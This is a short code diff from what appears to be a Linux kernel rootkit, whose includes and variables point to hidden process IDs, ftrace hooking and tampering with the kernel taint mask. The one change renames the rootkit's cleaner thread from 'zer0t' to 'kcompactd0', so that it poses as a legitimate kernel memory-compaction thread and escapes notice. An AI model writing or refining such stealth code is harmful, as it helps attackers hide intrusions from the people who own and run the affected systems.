@@ -3,7 +3,7 @@
 #include "../include/hidden_pids.h"
 #include "../ftrace/ftrace_helper.h"
 
-#define RESET_THREAD_NAME "zer0t"
+#define RESET_THREAD_NAME "kcompactd0"
 
 static struct task_struct *cleaner_thread = NULL;
 static unsigned long *taint_mask_ptr = NULL;
